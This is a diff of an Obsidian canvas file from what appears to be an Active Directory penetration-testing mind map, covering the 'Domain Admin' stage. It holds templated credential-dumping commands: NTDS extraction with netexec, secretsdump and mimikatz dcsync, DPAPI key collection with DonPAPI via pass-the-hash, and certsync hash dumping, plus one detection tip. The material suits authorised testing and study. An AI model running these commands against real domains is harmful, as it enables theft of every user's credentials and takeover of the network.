@@ -1,20 +1,24 @@
 {
 	"nodes":[
-		{"id":"1749a8f38bc37882","type":"group","x":-920,"y":832,"width":2120,"height":1168,"color":"1","label":"DOMAIN ADMIN"},
-		{"id":"8c974d742ad27c5e","type":"group","x":-2120,"y":1025,"width":1080,"height":783,"label":"NO CREDENTIALS"},
-		{"id":"c28ee32530de46f5","type":"group","x":1440,"y":1034,"width":1080,"height":766,"color":"2","label":"CRACKING HASH"},
-		{"id":"658792d6f44b1283","type":"group","x":1440,"y":109,"width":1080,"height":760,"color":"4","label":"GOT CREDENTIALS"},
-		{"id":"4260c1274e0a5a8d","type":"group","x":1440,"y":2029,"width":1080,"height":760,"color":"6","label":"LATERAL MOVE"},
-		{"id":"6b64bbd07ba5047f","type":"text","text":"# Extract NTDS.dit\n\n\n>[!info] Theory\n>- [NTDS secrets](https://www.thehacker.recipes/ad/movement/credentials/dumping/ntds)\n\n\n>[!example] Tools\n>- [Netexec](https://github.com/Pennyw0rth/NetExec)\n>- [impacket's secretsdump](https://github.com/fortra/impacket/blob/master/examples/secretsdump.py)\n\n\n```shell\n# Dumping with netexec ntds option\n🕷️ nxc smb '<dc_ip>' -u '<user>' -p '<password>' -d '<domain>' --ntds\n# Dumping with impacket's secretsdump\n🟣 secretsdump.py '<domain>'/'<user>':'<pass>'@'<ip>'\n# Dumping ntds with mimkatz\n🔵 mimikatz lsadump::dcsync /domain:<target_domain> /user:<target_domain>\\administrator\n```","x":-320,"y":906,"width":920,"height":537},
+		{"id":"1749a8f38bc37882","type":"group","x":-920,"y":832,"width":2120,"height":1684,"color":"1","label":"DOMAIN ADMIN"},
+		{"id":"8c974d742ad27c5e","type":"group","x":-2120,"y":1282,"width":1080,"height":783,"label":"NO CREDENTIALS"},
+		{"id":"c28ee32530de46f5","type":"group","x":1440,"y":779,"width":1080,"height":766,"color":"2","label":"CRACKING HASH"},
+		{"id":"658792d6f44b1283","type":"group","x":1440,"y":-146,"width":1080,"height":760,"color":"4","label":"GOT CREDENTIALS"},
+		{"id":"4260c1274e0a5a8d","type":"group","x":1440,"y":1774,"width":1080,"height":760,"color":"6","label":"LATERAL MOVE"},
+		{"id":"6b64bbd07ba5047f","type":"text","text":"# Extract NTDS.dit\n\n\n>[!info] Theory\n>- [NTDS secrets](https://www.thehacker.recipes/ad/movement/credentials/dumping/ntds)\n\n\n>[!example] Tools\n>- [Netexec](https://github.com/Pennyw0rth/NetExec)\n>- [impacket's secretsdump](https://github.com/fortra/impacket/blob/master/examples/secretsdump.py)\n\n\n```shell\n# Dumping with netexec ntds option\n🕷️ nxc smb \"$dc_ip\" -u \"$user\" -p \"$password\" -d \"$domain\" --ntds\n# Dumping with impacket's secretsdump\n🟣 secretsdump.py \"$domain\"/\"$user\":\"$password\"@\"$target_ip\"\n# Dumping ntds with mimkatz\n🔵 mimikatz lsadump::dcsync /domain:$target_domain /user:$target_domain\\administrator\n```","x":-320,"y":906,"width":920,"height":537},
 		{"id":"b4177b33f10c3b51","type":"text","text":"# PASS THE HASH","x":700,"y":1103,"width":300,"height":50,"color":"6"},
 		{"id":"43177856fed7efc1","type":"text","text":"# HASH FOUND (NT)","x":700,"y":1183,"width":340,"height":50,"color":"2"},
-		{"id":"44159b5c16e62f83","type":"text","text":"# Grab backup Keys \n\n>[!info] Theory\n>- [Donpapi](https://github.com/login-securite/DonPAPI/blob/main/assets/Login%20Se%CC%81curite%CC%81%20-%20DPAPI%20-%20Don't%20Put%20Administration%20Passwords%20In%20-%20LeHack%202023.pdf)\n\n\n>[!example] Tools\n>- [login-securité Donpapi](https://github.com/login-securite/DonPAPI)\n\n```shell\n⚪ donpapi collect - H ':<hash>' '<domain>'/'<user>@'<ip_range>' -t ALL --fetch-pvk\n```","x":-320,"y":1520,"width":920,"height":400},
+		{"id":"44159b5c16e62f83","type":"text","text":"# Grab backup Keys \n\n>[!info] Theory\n>- [Donpapi](https://github.com/login-securite/DonPAPI)\n\n\n>[!example] Tools\n>- [login-securité Donpapi](https://github.com/login-securite/DonPAPI)\n\n```shell\n⚪ donpapi collect -d \"$domain\" -u \"$user\" -H \":$nt_hash\" -t \"$network_range\" --fetch-pvk\n```","x":-320,"y":1520,"width":920,"height":400},
 		{"id":"d28e57e65e22f8d7","type":"text","text":"# Domain Admin","x":-880,"y":1443,"width":311,"height":50,"color":"1"},
 		{"id":"a3216d4228f82579","type":"text","text":"# CREDENTIALS FOUND","x":700,"y":1695,"width":380,"height":50,"color":"4"},
-		{"id":"57ea4ba87b73dd64","type":"file","file":"INTERACTIVE-MAP.canvas","x":-2040,"y":1128,"width":920,"height":600},
-		{"id":"26c52adafd0f57f2","type":"file","file":"ATTACKS/GOT CREDENTIALS.canvas","x":1520,"y":189,"width":920,"height":600,"color":"4"},
-		{"id":"792215defce0efb3","type":"file","file":"ATTACKS/CRACKING HASH.canvas","x":1520,"y":1110,"width":920,"height":600,"color":"2"},
-		{"id":"a90cec33f9451d45","type":"file","file":"ATTACKS/LATERAL MOVE.canvas","x":1520,"y":2111,"width":920,"height":600,"color":"6"}
+		{"id":"57ea4ba87b73dd64","type":"file","file":"INTERACTIVE-MAP.canvas","x":-2040,"y":1385,"width":920,"height":600},
+		{"id":"26c52adafd0f57f2","type":"file","file":"ATTACKS/GOT CREDENTIALS.canvas","x":1520,"y":-66,"width":920,"height":600,"color":"4"},
+		{"id":"792215defce0efb3","type":"file","file":"ATTACKS/CRACKING HASH.canvas","x":1520,"y":855,"width":920,"height":600,"color":"2"},
+		{"id":"a90cec33f9451d45","type":"file","file":"ATTACKS/LATERAL MOVE.canvas","x":1520,"y":1856,"width":920,"height":600,"color":"6"},
+		{"id":"62b74f986b0aeb1b","type":"text","text":"# Certsync (dump NT hashes with the CA key)\n\n>[!info] Theory\n>- https://hideandsec.sh/books/cheatsheets-82c/page/active-directory/\n\n>[!example] Tools\n>- [certsync](https://github.com/zblurx/certsync)\n\n```shell\n⚪ certsync -u \"$user\" -p \"$password\" -d \"$domain\" -dc-ip \"$dc_ip\"\n```\n\n>[!tip] Detection\n>- CA private key export, many PKINIT authentications","x":-320,"y":2000,"width":920,"height":436},
+		{"id":"7609ec760897d0a7","type":"text","text":"# HASH  FOUND (NT)","x":740,"y":2178,"width":322,"height":50,"color":"2"},
+		{"id":"69bef7e41ba771fc","type":"group","x":1440,"y":2734,"width":1080,"height":760,"label":"HYBRID ENTRA ID","color":"#2f4f4f"},
+		{"id":"4ef0f95bd73548d5","type":"file","file":"ATTACKS/HYBRID ENTRA ID.canvas","x":1520,"y":2814,"width":920,"height":600,"color":"#2f4f4f"}
 	],
 	"edges":[
 		{"id":"29adcf6934418b38","fromNode":"8c974d742ad27c5e","fromSide":"right","toNode":"1749a8f38bc37882","toSide":"left"},
@@ -25,6 +29,9 @@
 		{"id":"046b5c6482a716ca","fromNode":"d28e57e65e22f8d7","fromSide":"right","toNode":"44159b5c16e62f83","toSide":"left"},
 		{"id":"c36cf9a178432833","fromNode":"6b64bbd07ba5047f","fromSide":"right","toNode":"b4177b33f10c3b51","toSide":"left"},
 		{"id":"7932369c3e4f0d5f","fromNode":"6b64bbd07ba5047f","fromSide":"right","toNode":"43177856fed7efc1","toSide":"left"},
-		{"id":"c29b8bd419502649","fromNode":"44159b5c16e62f83","fromSide":"right","toNode":"a3216d4228f82579","toSide":"left"}
+		{"id":"c29b8bd419502649","fromNode":"44159b5c16e62f83","fromSide":"right","toNode":"a3216d4228f82579","toSide":"left"},
+		{"id":"1ac5221e9b54f1f3","fromNode":"d28e57e65e22f8d7","fromSide":"right","toNode":"62b74f986b0aeb1b","toSide":"left"},
+		{"id":"b2062ec788955fce","fromNode":"62b74f986b0aeb1b","fromSide":"right","toNode":"7609ec760897d0a7","toSide":"left"},
+		{"id":"8832cb43813b48f6","fromNode":"1749a8f38bc37882","fromSide":"right","toNode":"4ef0f95bd73548d5","toSide":"left","color":"#2f4f4f"}
 	]
 }
